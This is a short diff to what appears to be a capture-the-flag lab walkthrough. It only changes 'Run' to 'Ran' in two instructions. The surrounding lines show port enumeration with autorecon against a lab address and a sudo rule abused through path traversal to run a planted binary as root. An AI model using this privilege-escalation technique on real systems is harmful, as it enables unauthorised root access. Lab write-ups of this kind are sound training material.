@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.237.90
@@ -249,7 +249,7 @@ EOF
 tanto@lab-pg-10-debian10-seppuku1-245-187:~/.cgi_bin$ chmod +x bin
 ```
 
-Run the sudo rule as `samurai` to execute the planted binary as root:
+Ran the sudo rule as `samurai` to execute the planted binary as root:
 
 ```
 samurai@lab-pg-10-debian10-seppuku1-245-187:~$ sudo /../../../../../../home/tanto/.cgi_bin/bin /tmp/*
